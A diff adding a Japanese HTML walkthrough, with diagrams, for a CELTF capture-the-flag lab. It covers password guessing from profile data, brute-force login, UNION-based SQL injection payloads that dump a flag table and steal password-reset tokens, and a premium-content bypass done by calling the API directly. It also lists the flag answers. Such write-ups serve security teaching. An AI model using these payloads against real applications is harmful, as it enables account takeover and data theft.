@@ -1,0 +1,457 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CELTF 全フラグ攻略 図解マニュアル</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:"Hiragino Sans","Yu Gothic UI",sans-serif;background:#0f1220;color:#e8e8e8;font-size:15px;line-height:1.7}
+code{font-family:"SF Mono","Menlo",monospace;background:#1b2140;border:1px solid #2c3358;border-radius:4px;padding:1px 6px;font-size:13px;color:#9fd}
+.wrap{max-width:1000px;margin:0 auto;padding:24px 18px}
+
+nav{background:#171b2e;border-bottom:1px solid #2c3358;padding:12px 18px;display:flex;gap:14px;flex-wrap:wrap;align-items:center;position:sticky;top:0;z-index:20}
+nav b{color:#5eead4}
+nav a{color:#9aa3c7;text-decoration:none;font-size:14px;white-space:nowrap}
+nav a:hover{color:#fff}
+
+h1{font-size:28px;margin:18px 0 6px}
+h2{font-size:21px;margin:8px 0 4px;color:#fff}
+.phase{font-size:13px;color:#0b0e1a;background:#5eead4;display:inline-block;padding:3px 12px;border-radius:5px;font-weight:bold}
+.lead{color:#aab;font-size:14px;margin:4px 0 0}
+
+/* 図カード：白背景で図がくっきり */
+.fig{background:#f7f8fc;border:1px solid #2c3358;border-radius:14px;padding:8px;margin:18px 0;overflow-x:auto}
+.fig svg{display:block;width:100%;height:auto;min-width:680px}
+.figcap{color:#8a93b8;font-size:13px;text-align:center;padding:6px 0 2px}
+
+/* 操作ステップの細かい注記 */
+.do{background:#171b2e;border:1px solid #2c3358;border-left:4px solid #5eead4;border-radius:8px;padding:12px 16px;margin:12px 0}
+.do h4{color:#5eead4;font-size:15px;margin-bottom:6px}
+.do ol{padding-left:20px}
+.do li{margin:7px 0}
+.tap{color:#ffd166;font-weight:bold}
+.warn{background:#2a1015;border-left:4px solid #ff5a6e;border-radius:8px;padding:11px 15px;margin:12px 0;color:#ffb3bb;font-size:14px}
+.got{background:#0f2e22;border:1px solid #1e5a44;border-radius:8px;padding:11px 15px;margin:12px 0;color:#7ef0c2;font-size:14px;font-weight:bold}
+
+section{padding:26px 0;border-top:1px dashed #2c3358}
+.copy{background:#0b0e1a;border:1px solid #2c3358;border-radius:8px;padding:10px 12px;margin:8px 0;font-family:"SF Mono",monospace;font-size:12.5px;color:#cfe9ff;overflow-x:auto;white-space:pre}
+footer{text-align:center;color:#566;padding:30px;font-size:13px}
+</style>
+</head>
+<body>
+
+<nav>
+  <b>🚩 CELTF図解</b>
+  <a href="#whole">①全体地図</a>
+  <a href="#road">②攻略の道</a>
+  <a href="#p1">③ログイン突破</a>
+  <a href="#p2">④SQLi</a>
+  <a href="#p3">⑤制限バイパス</a>
+</nav>
+
+<div class="wrap">
+
+<h1>CELTF「CS学習サイト」<br>全フラグ攻略 図解マニュアル</h1>
+<p class="lead">対象：<code>http://target2.jail.celtf.com</code>（許可された演習環境のみ）。他サイトへの使用は犯罪です。</p>
+
+<!-- ===================== ① 全体地図 ===================== -->
+<section id="whole">
+<span class="phase">① 全体像</span>
+<h2>このサイトは「3つの箱」でできている</h2>
+<p class="lead">あなた（PC）→ サーバー → データベース。フラグ🚩はサーバーとDBの中に隠れています。</p>
+
+<div class="fig">
+<svg viewBox="0 0 920 430" xmlns="http://www.w3.org/2000/svg" font-family="sans-serif">
+  <defs>
+    <marker id="arw" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto">
+      <path d="M0,0 L10,5 L0,10 z" fill="#2a5fd4"/>
+    </marker>
+    <marker id="arwR" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto">
+      <path d="M0,0 L10,5 L0,10 z" fill="#e63946"/>
+    </marker>
+  </defs>
+
+  <!-- YOU -->
+  <rect x="20" y="150" width="170" height="130" rx="12" fill="#dce6ff" stroke="#2a5fd4" stroke-width="2"/>
+  <text x="105" y="180" text-anchor="middle" font-size="34">💻</text>
+  <text x="105" y="222" text-anchor="middle" font-size="16" font-weight="bold" fill="#16203a">あなた</text>
+  <text x="105" y="244" text-anchor="middle" font-size="12" fill="#445">Chrome / Postman</text>
+  <text x="105" y="262" text-anchor="middle" font-size="12" fill="#445">curl など</text>
+
+  <!-- SERVER -->
+  <rect x="360" y="120" width="200" height="200" rx="12" fill="#fff4e0" stroke="#d98a00" stroke-width="2"/>
+  <text x="460" y="150" text-anchor="middle" font-size="28">🖥️</text>
+  <text x="460" y="180" text-anchor="middle" font-size="15" font-weight="bold" fill="#5a3d00">サーバー</text>
+  <text x="460" y="200" text-anchor="middle" font-size="11" fill="#7a5">nginx + API(FastAPI)</text>
+  <rect x="378" y="214" width="164" height="34" rx="6" fill="#ffe0b0" stroke="#d98a00"/>
+  <text x="460" y="236" text-anchor="middle" font-size="12" fill="#5a3d00">/api/question/normal 🚩①</text>
+  <rect x="378" y="256" width="164" height="34" rx="6" fill="#ffe0b0" stroke="#d98a00"/>
+  <text x="460" y="278" text-anchor="middle" font-size="12" fill="#5a3d00">/api/question/premium 🚩④</text>
+
+  <!-- DB -->
+  <rect x="720" y="70" width="180" height="300" rx="12" fill="#e3f7ea" stroke="#2a9d4a" stroke-width="2"/>
+  <text x="810" y="100" text-anchor="middle" font-size="26">🗄️</text>
+  <text x="810" y="124" text-anchor="middle" font-size="15" font-weight="bold" fill="#0d4a26">データベース</text>
+  <!-- tables -->
+  <rect x="736" y="138" width="148" height="40" rx="5" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="810" y="156" text-anchor="middle" font-size="13" font-weight="bold" fill="#b01">flag テーブル 🚩②</text>
+  <text x="810" y="172" text-anchor="middle" font-size="11" fill="#777">列: flag</text>
+
+  <rect x="736" y="186" width="148" height="44" rx="5" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="810" y="204" text-anchor="middle" font-size="12" font-weight="bold" fill="#b01">reset_password_token 🚩③</text>
+  <text x="810" y="220" text-anchor="middle" font-size="11" fill="#777">列: email, token</text>
+
+  <rect x="736" y="238" width="148" height="36" rx="5" fill="#fff" stroke="#2a9d4a"/>
+  <text x="810" y="260" text-anchor="middle" font-size="12" fill="#0d4a26">questions（問題）</text>
+
+  <rect x="736" y="282" width="148" height="32" rx="5" fill="#fff" stroke="#2a9d4a"/>
+  <text x="810" y="302" text-anchor="middle" font-size="12" fill="#0d4a26">users（利用者）</text>
+
+  <!-- arrows -->
+  <line x1="192" y1="200" x2="356" y2="200" stroke="#2a5fd4" stroke-width="3" marker-end="url(#arw)"/>
+  <text x="274" y="190" text-anchor="middle" font-size="12" fill="#2a5fd4" font-weight="bold">リクエスト送信</text>
+  <line x1="562" y1="230" x2="716" y2="200" stroke="#2a9d4a" stroke-width="3" marker-end="url(#arw)"/>
+  <text x="640" y="200" text-anchor="middle" font-size="12" fill="#2a9d4a" font-weight="bold">SQLで問い合わせ</text>
+
+  <!-- 攻撃の赤線：SQLi -->
+  <path d="M105,150 C105,40 640,30 640,250" fill="none" stroke="#e63946" stroke-width="2.5" stroke-dasharray="7 5" marker-end="url(#arwR)"/>
+  <text x="380" y="32" text-anchor="middle" font-size="13" fill="#e63946" font-weight="bold">SQLインジェクションで questions の入口から DB を直接読む（🚩②③）</text>
+</svg>
+</div>
+<p class="figcap">▲ 赤い点線＝SQLインジェクションの攻撃経路。問題の入口からDBの奥（flag・token）まで一直線に届いてしまう。</p>
+</section>
+
+<!-- ===================== ② 攻略の道 ===================== -->
+<section id="road">
+<span class="phase">② 攻略ロードマップ</span>
+<h2>4つのフラグへの道（上から順にたどる）</h2>
+
+<div class="fig">
+<svg viewBox="0 0 920 520" xmlns="http://www.w3.org/2000/svg" font-family="sans-serif">
+  <defs>
+    <marker id="a2" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto">
+      <path d="M0,0 L10,5 L0,10 z" fill="#444"/>
+    </marker>
+  </defs>
+  <!-- box helper styles via inline -->
+  <!-- START -->
+  <rect x="330" y="14" width="260" height="48" rx="10" fill="#dce6ff" stroke="#2a5fd4" stroke-width="2"/>
+  <text x="460" y="38" text-anchor="middle" font-size="14" font-weight="bold" fill="#16203a">STEP0 profile.html を開く</text>
+  <text x="460" y="54" text-anchor="middle" font-size="12" fill="#445">個人情報（誕生日・好きなチーム）をメモ</text>
+  <line x1="460" y1="62" x2="460" y2="86" stroke="#444" stroke-width="2" marker-end="url(#a2)"/>
+
+  <rect x="330" y="88" width="260" height="48" rx="10" fill="#fff4e0" stroke="#d98a00" stroke-width="2"/>
+  <text x="460" y="112" text-anchor="middle" font-size="14" font-weight="bold" fill="#5a3d00">STEP1 パスワード推測 → ログイン</text>
+  <text x="460" y="128" text-anchor="middle" font-size="12" fill="#7a5">barcelona0503 で認証成功</text>
+  <line x1="460" y1="136" x2="460" y2="158" stroke="#444" stroke-width="2"/>
+
+  <!-- 分岐線 -->
+  <line x1="460" y1="158" x2="160" y2="158" stroke="#444" stroke-width="2"/>
+  <line x1="460" y1="158" x2="760" y2="158" stroke="#444" stroke-width="2"/>
+  <line x1="160" y1="158" x2="160" y2="186" stroke="#444" stroke-width="2" marker-end="url(#a2)"/>
+  <line x1="460" y1="158" x2="460" y2="186" stroke="#444" stroke-width="2" marker-end="url(#a2)"/>
+  <line x1="760" y1="158" x2="760" y2="186" stroke="#444" stroke-width="2" marker-end="url(#a2)"/>
+
+  <!-- 左：フラグ① -->
+  <rect x="40" y="188" width="240" height="60" rx="10" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="160" y="210" text-anchor="middle" font-size="13" font-weight="bold" fill="#b01">🚩① normal API を直叩き</text>
+  <text x="160" y="228" text-anchor="middle" font-size="11" fill="#555">GET /api/question/normal/...</text>
+  <text x="160" y="243" text-anchor="middle" font-size="11" fill="#2a9d4a">cf2e717e-…</text>
+
+  <!-- 右：フラグ④ -->
+  <rect x="640" y="188" width="240" height="60" rx="10" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="760" y="210" text-anchor="middle" font-size="13" font-weight="bold" fill="#b01">🚩④ premium API を直叩き</text>
+  <text x="760" y="228" text-anchor="middle" font-size="11" fill="#555">通常ユーザーのままでOK</text>
+  <text x="760" y="243" text-anchor="middle" font-size="11" fill="#2a9d4a">dafa2d06-…</text>
+
+  <!-- 中央：SQLi へ -->
+  <rect x="330" y="188" width="260" height="48" rx="10" fill="#2a1015" stroke="#ff5a6e" stroke-width="2"/>
+  <text x="460" y="210" text-anchor="middle" font-size="14" font-weight="bold" fill="#ffb3bb">STEP2 SQLインジェクション</text>
+  <text x="460" y="226" text-anchor="middle" font-size="11" fill="#ff9aa6">free/answer の plan が弱点</text>
+  <line x1="460" y1="236" x2="460" y2="262" stroke="#444" stroke-width="2"/>
+
+  <!-- SQLi 分岐 -->
+  <line x1="460" y1="262" x2="300" y2="262" stroke="#444" stroke-width="2"/>
+  <line x1="460" y1="262" x2="620" y2="262" stroke="#444" stroke-width="2"/>
+  <line x1="300" y1="262" x2="300" y2="288" stroke="#444" stroke-width="2" marker-end="url(#a2)"/>
+  <line x1="620" y1="262" x2="620" y2="288" stroke="#444" stroke-width="2" marker-end="url(#a2)"/>
+
+  <rect x="180" y="290" width="240" height="60" rx="10" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="300" y="312" text-anchor="middle" font-size="13" font-weight="bold" fill="#b01">🚩② flag テーブルを直読み</text>
+  <text x="300" y="330" text-anchor="middle" font-size="11" fill="#555">select flag from flag</text>
+  <text x="300" y="345" text-anchor="middle" font-size="11" fill="#2a9d4a">96376dd6-…</text>
+
+  <rect x="500" y="290" width="240" height="76" rx="10" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="620" y="312" text-anchor="middle" font-size="13" font-weight="bold" fill="#b01">トークンを盗む</text>
+  <text x="620" y="330" text-anchor="middle" font-size="11" fill="#555">select token from</text>
+  <text x="620" y="344" text-anchor="middle" font-size="11" fill="#555">reset_password_token</text>
+  <line x1="620" y1="366" x2="620" y2="392" stroke="#444" stroke-width="2" marker-end="url(#a2)"/>
+
+  <rect x="500" y="394" width="240" height="60" rx="10" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="620" y="416" text-anchor="middle" font-size="13" font-weight="bold" fill="#b01">🚩③ そのトークンでリセット</text>
+  <text x="620" y="434" text-anchor="middle" font-size="11" fill="#555">POST /api/user/reset/password</text>
+  <text x="620" y="449" text-anchor="middle" font-size="11" fill="#2a9d4a">d919bc22-…</text>
+</svg>
+</div>
+<p class="figcap">▲ STEP0→1 を済ませれば、①④はすぐ取れる。②③はSQLインジェクションで奥のDBから取る。</p>
+</section>
+
+<!-- ===================== ③ フェーズ1 ===================== -->
+<section id="p1">
+<span class="phase">③ フェーズ1</span>
+<h2>ログイン突破 → 🚩① 🚩④</h2>
+
+<div class="do">
+<h4>STEP 0：ヒントを集める（ブラウザ）</h4>
+<ol>
+<li>Chromeのアドレスバーに <code>http://target2.jail.celtf.com/profile.html</code> と打って Enter</li>
+<li>表示された個人情報を全部メモする👇</li>
+</ol>
+</div>
+
+<div class="fig">
+<svg viewBox="0 0 920 250" xmlns="http://www.w3.org/2000/svg" font-family="sans-serif">
+  <defs><marker id="a3" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#d98a00"/></marker></defs>
+  <!-- profile card -->
+  <rect x="30" y="30" width="330" height="190" rx="10" fill="#fff" stroke="#888" stroke-width="1.5"/>
+  <text x="50" y="58" font-size="14" font-weight="bold" fill="#222">Name: John</text>
+  <text x="50" y="86" font-size="13" fill="#333">Email : john@example.com</text>
+  <text x="50" y="112" font-size="13" fill="#333">誕生日 : 1980 / 05 / 03</text>
+  <text x="50" y="138" font-size="13" fill="#333">出身地 : Tokyo</text>
+  <text x="50" y="164" font-size="13" fill="#333">趣味 : Soccer</text>
+  <text x="50" y="190" font-size="13" fill="#333">好きなチーム : Barcelona</text>
+
+  <!-- arrow -->
+  <line x1="368" y1="120" x2="470" y2="120" stroke="#d98a00" stroke-width="3" marker-end="url(#a3)"/>
+  <text x="418" y="108" text-anchor="middle" font-size="12" fill="#d98a00" font-weight="bold">組み合わせる</text>
+
+  <!-- combine -->
+  <rect x="480" y="60" width="410" height="120" rx="10" fill="#fff4e0" stroke="#d98a00" stroke-width="2"/>
+  <text x="685" y="90" text-anchor="middle" font-size="13" fill="#5a3d00">よくある作り方：好きなもの ＋ 誕生日の数字</text>
+  <rect x="540" y="104" width="290" height="44" rx="8" fill="#fff" stroke="#2a9d4a" stroke-width="2"/>
+  <text x="685" y="132" text-anchor="middle" font-size="20" font-weight="bold" fill="#0d4a26">barcelona0503</text>
+  <text x="685" y="168" text-anchor="middle" font-size="11" fill="#7a5">Barcelona ＋ 05 ＋ 03</text>
+</svg>
+</div>
+<p class="figcap">▲ 人は「好きなもの＋誕生日」でパスワードを作りがち。だから個人情報が漏れると破られる。</p>
+
+<div class="warn">⚠️ パスワードが分からない場合は、6個の単語を2〜3個ずつ全組み合わせ（数百通り）でログインAPIに自動送信＝<b>ブルートフォース</b>。プログラムなら一瞬。今回は <code>barcelona0503</code> が正解。</div>
+
+<div class="do">
+<h4>STEP 1：ログインできるか確認（Postman）</h4>
+<p class="lead" style="margin-bottom:6px">下のPostman画面の番号の順にクリック・入力します👇</p>
+</div>
+
+<!-- Postman モック：Basic Auth + POST -->
+<div class="fig">
+<svg viewBox="0 0 920 360" xmlns="http://www.w3.org/2000/svg" font-family="sans-serif">
+  <defs><marker id="ap" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#e63946"/></marker></defs>
+  <!-- window -->
+  <rect x="20" y="20" width="640" height="320" rx="10" fill="#fff" stroke="#999"/>
+  <rect x="20" y="20" width="640" height="34" rx="10" fill="#eee" stroke="#999"/>
+  <text x="36" y="42" font-size="13" fill="#555" font-weight="bold">Postman</text>
+
+  <!-- method + url row -->
+  <rect x="40" y="70" width="80" height="36" rx="6" fill="#fff0e0" stroke="#d98a00" stroke-width="2"/>
+  <text x="80" y="93" text-anchor="middle" font-size="14" font-weight="bold" fill="#d98a00">POST</text>
+  <rect x="128" y="70" width="430" height="36" rx="6" fill="#f4f6fb" stroke="#bbb"/>
+  <text x="142" y="93" font-size="12" fill="#333">…celtf.com/api/user/_authorize</text>
+  <rect x="566" y="70" width="74" height="36" rx="6" fill="#2a5fd4"/>
+  <text x="603" y="93" text-anchor="middle" font-size="14" font-weight="bold" fill="#fff">Send</text>
+
+  <!-- tabs -->
+  <text x="44" y="140" font-size="12" fill="#999">Params</text>
+  <text x="110" y="140" font-size="12" font-weight="bold" fill="#2a5fd4">Authorization</text>
+  <line x1="106" y1="146" x2="186" y2="146" stroke="#2a5fd4" stroke-width="2"/>
+  <text x="200" y="140" font-size="12" fill="#999">Headers</text>
+  <text x="266" y="140" font-size="12" fill="#999">Body</text>
+
+  <!-- auth area -->
+  <text x="44" y="172" font-size="12" fill="#555">Type:</text>
+  <rect x="90" y="158" width="120" height="26" rx="5" fill="#f4f6fb" stroke="#bbb"/>
+  <text x="100" y="176" font-size="12" font-weight="bold" fill="#333">Basic Auth</text>
+  <text x="44" y="208" font-size="12" fill="#555">Username</text>
+  <rect x="130" y="194" width="280" height="26" rx="5" fill="#fff" stroke="#bbb"/>
+  <text x="140" y="212" font-size="12" fill="#333">john@example.com</text>
+  <text x="44" y="244" font-size="12" fill="#555">Password</text>
+  <rect x="130" y="230" width="280" height="26" rx="5" fill="#fff" stroke="#bbb"/>
+  <text x="140" y="248" font-size="12" fill="#333">barcelona0503</text>
+
+  <!-- response -->
+  <rect x="40" y="280" width="600" height="44" rx="6" fill="#0f2e22" stroke="#1e5a44"/>
+  <text x="54" y="300" font-size="12" fill="#7ef0c2">200 OK</text>
+  <text x="54" y="318" font-size="12" fill="#9fd">{"course":{"normal":true,"premium":false}}</text>
+
+  <!-- number badges + arrows on the right -->
+  <circle cx="80" cy="60" r="13" fill="#e63946"/><text x="80" y="65" text-anchor="middle" font-size="13" fill="#fff" font-weight="bold">1</text>
+  <circle cx="148" cy="124" r="13" fill="#e63946"/><text x="148" y="129" text-anchor="middle" font-size="13" fill="#fff" font-weight="bold">2</text>
+  <circle cx="150" cy="148" r="13" fill="#e63946"/><text x="150" y="153" text-anchor="middle" font-size="12" fill="#fff" font-weight="bold">3</text>
+  <circle cx="603" cy="60" r="13" fill="#e63946"/><text x="603" y="65" text-anchor="middle" font-size="13" fill="#fff" font-weight="bold">5</text>
+
+  <!-- explanations -->
+  <text x="690" y="78" font-size="13" fill="#16203a" font-weight="bold">① メソッドを POST にする</text>
+  <text x="690" y="100" font-size="11" fill="#b01">（マニュアルのGETは誤り！）</text>
+  <text x="690" y="134" font-size="13" fill="#16203a" font-weight="bold">② Authorization タブ</text>
+  <text x="690" y="160" font-size="13" fill="#16203a" font-weight="bold">③ Type を Basic Auth に</text>
+  <text x="690" y="186" font-size="13" fill="#16203a" font-weight="bold">④ ユーザー名/パスワード入力</text>
+  <text x="690" y="230" font-size="13" fill="#16203a" font-weight="bold">⑤ Send を押す</text>
+  <text x="690" y="252" font-size="11" fill="#2a9d4a">→ 200 OK が返ればログイン成功</text>
+</svg>
+</div>
+<p class="figcap">▲ この Authorization 設定（Basic Auth）は、このあと全部のリクエストで使い回す。</p>
+
+<div class="do">
+<h4>STEP 2：🚩① と 🚩④ を取る</h4>
+<p>メソッドを <span class="tap">GET</span> に変えて、URLだけ差し替えて Send するだけ。Authorization（Basic Auth）はそのまま。</p>
+</div>
+
+<div class="copy">🚩① GET  http://target2.jail.celtf.com/api/question/normal/N2Y5MTZkZTctZDMxYy00ZDhjLTk1MGYtMGFkOGZhMDc1NDgx
+🚩④ GET  http://target2.jail.celtf.com/api/question/premium/ZjM2OTNkMzMtNmY3Ni00MzY3LTliMGEtY2JlYmNjZjM2NDg1</div>
+<div class="got">🚩① = cf2e717e-542f-45f5-87da-e3dd0ffbd93a　／　🚩④ = dafa2d06-de6e-44a5-8082-9731ed484d97</div>
+<p class="lead">※URL末尾の長い文字列＝JSファイル <code>/js/index.d18bccfd.js</code> の中にある「問題ID」。中身はただのUUIDをBase64にしただけ。premiumは会員じゃなくても取れてしまう＝サーバーが会員チェックをしていない（フェーズ3で詳しく）。</p>
+</section>
+
+<!-- ===================== ④ SQLi ===================== -->
+<section id="p2">
+<span class="phase">④ フェーズ2</span>
+<h2>SQLインジェクション → 🚩② 🚩③</h2>
+
+<h3 style="color:#fff;margin:10px 0 4px;font-size:16px">なぜ破れる？ サーバーの中で起きていること</h3>
+<div class="fig">
+<svg viewBox="0 0 920 300" xmlns="http://www.w3.org/2000/svg" font-family="sans-serif">
+  <!-- normal -->
+  <text x="30" y="40" font-size="14" font-weight="bold" fill="#0d4a26">✅ 正常：plan に "free" を入れたとき</text>
+  <rect x="30" y="52" width="860" height="40" rx="6" fill="#e3f7ea" stroke="#2a9d4a"/>
+  <text x="44" y="78" font-size="14" fill="#0d4a26" font-family="monospace">SELECT answer FROM questions WHERE plan = '<tspan fill="#2a9d4a" font-weight="bold">free</tspan>' AND id = 1 AND answer = 'test'</text>
+
+  <!-- attack -->
+  <text x="30" y="138" font-size="14" font-weight="bold" fill="#b01">🔓 攻撃：plan に "free' union all select … -- " を入れると</text>
+  <rect x="30" y="150" width="860" height="58" rx="6" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="44" y="176" font-size="13" fill="#333" font-family="monospace">SELECT answer FROM questions WHERE plan = '<tspan fill="#2a9d4a" font-weight="bold">free</tspan>'<tspan fill="#e63946" font-weight="bold"> UNION ALL SELECT flag FROM flag</tspan></text>
+  <text x="44" y="196" font-size="13" fill="#333" font-family="monospace"><tspan fill="#e63946" font-weight="bold">LIMIT 1 OFFSET 1 -- </tspan>' AND id = 1 AND answer = 'test'</text>
+
+  <!-- annotations -->
+  <text x="120" y="240" font-size="12" fill="#0d4a26">↑ 元の質問</text>
+  <text x="360" y="240" font-size="12" fill="#e63946" font-weight="bold">↑ 攻撃者が追加した「DBから盗む」命令</text>
+  <text x="680" y="240" font-size="12" fill="#888">↑ -- で残りを無効化</text>
+  <line x1="150" y1="244" x2="150" y2="208" stroke="#0d4a26" stroke-width="1.5"/>
+  <line x1="430" y1="244" x2="430" y2="208" stroke="#e63946" stroke-width="1.5"/>
+  <line x1="700" y1="244" x2="700" y2="208" stroke="#888" stroke-width="1.5"/>
+
+  <text x="30" y="282" font-size="13" fill="#444">👉 入力した <tspan font-family="monospace" font-weight="bold">'</tspan>（クォート）が文字列の囲いを<tspan fill="#e63946" font-weight="bold">途中で閉じてしまい</tspan>、その後ろを命令として実行できてしまう。これがSQLインジェクション。</text>
+</svg>
+</div>
+
+<div class="warn">⚠️ <b>絶対に <code>' OR 1=1 --</code> を使わない。</b> 全データを一気に返そうとしてサーバーが落ち、過去に約2時間ダウン＝全員に迷惑。<b>必ず <code>LIMIT 1</code> で1件ずつ</b>取る。これがホワイトハッカーの責任。</div>
+
+<h3 style="color:#fff;margin:18px 0 4px;font-size:16px">データの抜き方は「3段ロケット」</h3>
+<div class="fig">
+<svg viewBox="0 0 920 220" xmlns="http://www.w3.org/2000/svg" font-family="sans-serif">
+  <defs><marker id="a4" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#2a5fd4"/></marker></defs>
+
+  <rect x="20" y="60" width="260" height="100" rx="10" fill="#dce6ff" stroke="#2a5fd4" stroke-width="2"/>
+  <text x="150" y="86" text-anchor="middle" font-size="15" font-weight="bold" fill="#16203a">①どんな表がある？</text>
+  <text x="150" y="112" text-anchor="middle" font-size="12" fill="#445" font-family="monospace">information_schema.tables</text>
+  <text x="150" y="138" text-anchor="middle" font-size="12" fill="#2a9d4a">→ flag / reset_password_token …</text>
+
+  <line x1="282" y1="110" x2="328" y2="110" stroke="#2a5fd4" stroke-width="3" marker-end="url(#a4)"/>
+
+  <rect x="332" y="60" width="260" height="100" rx="10" fill="#dce6ff" stroke="#2a5fd4" stroke-width="2"/>
+  <text x="462" y="86" text-anchor="middle" font-size="15" font-weight="bold" fill="#16203a">②その表の列名は？</text>
+  <text x="462" y="112" text-anchor="middle" font-size="11" fill="#445" font-family="monospace">information_schema.columns</text>
+  <text x="462" y="138" text-anchor="middle" font-size="12" fill="#2a9d4a">→ flag / email,token</text>
+
+  <line x1="594" y1="110" x2="640" y2="110" stroke="#2a5fd4" stroke-width="3" marker-end="url(#a4)"/>
+
+  <rect x="644" y="60" width="256" height="100" rx="10" fill="#e3f7ea" stroke="#2a9d4a" stroke-width="2"/>
+  <text x="772" y="86" text-anchor="middle" font-size="15" font-weight="bold" fill="#0d4a26">③中身を取る</text>
+  <text x="772" y="112" text-anchor="middle" font-size="12" fill="#445" font-family="monospace">select 列 from 表</text>
+  <text x="772" y="138" text-anchor="middle" font-size="12" fill="#b01">🚩フラグ獲得！</text>
+</svg>
+</div>
+
+<div class="do">
+<h4>Postman 共通設定（フェーズ2はずっとこれ）</h4>
+<ol>
+<li>メソッド <span class="tap">POST</span> ／ URL <code>…/api/question/free/answer</code></li>
+<li><span class="tap">Authorization</span> = Basic Auth（john@example.com / barcelona0503）＝STEP1のまま</li>
+<li><span class="tap">Headers</span> タブで <code>Content-Type: application/json</code></li>
+<li><span class="tap">Body</span> タブ → <span class="tap">raw</span> を選択 → 右のドロップダウンを <span class="tap">JSON</span> に</li>
+<li>下の枠の文字列を Body に貼って Send。<b>offset の数字を 1, 2, 3… と変えて</b>1件ずつ取る</li>
+</ol>
+</div>
+
+<p class="lead"><b>🚩② flagテーブルの中身を取る</b>（Bodyに貼る）：</p>
+<div class="copy">{"plan":"free' union all select flag from flag limit 1 offset 1-- ","id":1,"answer":"test"}</div>
+<div class="got">🚩② = 96376dd6-1fce-45be-9ee8-c3a9ab438385</div>
+
+<p class="lead" style="margin-top:14px"><b>🚩③ リセットトークンを盗む</b>（まずトークンを取る）：</p>
+<div class="copy">{"plan":"free' union all select token from reset_password_token limit 1 offset 1-- ","id":1,"answer":"test"}
+→ 返ってくる値： MzViMDY4MTFNelZpTURZNE1URQ</div>
+
+<p class="lead">次に <b>新しいタブ</b> で、そのトークンを使ってパスワードリセットAPIを叩く：</p>
+<div class="do">
+<ol>
+<li>メソッド <span class="tap">POST</span> ／ URL <code>…/api/user/reset/password</code></li>
+<li><span class="tap">Authorization = Basic Auth は必須！</span>（マニュアルはトークンだけだったが、実際は認証も要る）</li>
+<li>Body(raw/JSON) に下を貼って Send</li>
+</ol>
+</div>
+<div class="copy">{"token":"MzViMDY4MTFNelZpTURZNE1URQ"}</div>
+<div class="got">🚩③ = d919bc22-2b0d-48bc-8d40-43ee6a373b2d</div>
+</section>
+
+<!-- ===================== ⑤ フェーズ3 ===================== -->
+<section id="p3">
+<span class="phase">⑤ フェーズ3</span>
+<h2>フロントエンド制限バイパス → 🚩④ の仕組み</h2>
+<p class="lead">🚩④は既にフェーズ1で取れている。ここでは「なぜ会員じゃないのに取れたのか」を理解する。</p>
+
+<div class="fig">
+<svg viewBox="0 0 920 280" xmlns="http://www.w3.org/2000/svg" font-family="sans-serif">
+  <defs>
+    <marker id="a5" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#2a9d4a"/></marker>
+    <marker id="a5x" markerWidth="12" markerHeight="12" refX="9" refY="5" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#e63946"/></marker>
+  </defs>
+
+  <!-- 画面ルート -->
+  <rect x="20" y="30" width="250" height="90" rx="10" fill="#f4f6fb" stroke="#999"/>
+  <text x="145" y="58" text-anchor="middle" font-size="13" font-weight="bold" fill="#333">🌐 画面（ブラウザ）から</text>
+  <text x="145" y="82" text-anchor="middle" font-size="12" fill="#555">プレミアム問題をクリック</text>
+  <rect x="60" y="92" width="170" height="22" rx="5" fill="#ffe" stroke="#d98a00"/>
+  <text x="145" y="108" text-anchor="middle" font-size="11" fill="#b80">🔒「会員限定です」</text>
+
+  <line x1="272" y1="75" x2="330" y2="75" stroke="#e63946" stroke-width="2.5" marker-end="url(#a5x)"/>
+  <text x="300" y="64" text-anchor="middle" font-size="11" fill="#e63946">ここで止まる</text>
+
+  <rect x="335" y="40" width="250" height="70" rx="10" fill="#fff" stroke="#e63946" stroke-width="2"/>
+  <text x="460" y="66" text-anchor="middle" font-size="12" font-weight="bold" fill="#b01">JSの中だけで判定</text>
+  <text x="460" y="88" text-anchor="middle" font-size="11" fill="#555" font-family="monospace">if(course.premium) showLock()</text>
+  <text x="335" y="132" font-size="12" fill="#b01">↑ ロックは「見た目の演出」だけ</text>
+
+  <!-- API直叩きルート -->
+  <rect x="20" y="180" width="250" height="80" rx="10" fill="#dce6ff" stroke="#2a5fd4" stroke-width="2"/>
+  <text x="145" y="208" text-anchor="middle" font-size="13" font-weight="bold" fill="#16203a">⚡ API を直接叩くと</text>
+  <text x="145" y="232" text-anchor="middle" font-size="11" fill="#445">画面のロックを通らない</text>
+  <text x="145" y="250" text-anchor="middle" font-size="11" fill="#445">GET /api/question/premium/…</text>
+
+  <line x1="272" y1="220" x2="640" y2="220" stroke="#2a9d4a" stroke-width="3" marker-end="url(#a5)"/>
+  <text x="450" y="208" text-anchor="middle" font-size="12" fill="#2a9d4a" font-weight="bold">サーバーは会員チェックせず答える</text>
+
+  <rect x="645" y="185" width="250" height="70" rx="10" fill="#e3f7ea" stroke="#2a9d4a" stroke-width="2"/>
+  <text x="770" y="212" text-anchor="middle" font-size="13" font-weight="bold" fill="#0d4a26">🚩④ 取得</text>
+  <text x="770" y="234" text-anchor="middle" font-size="11" fill="#2a9d4a">dafa2d06-…</text>
+</svg>
+</div>
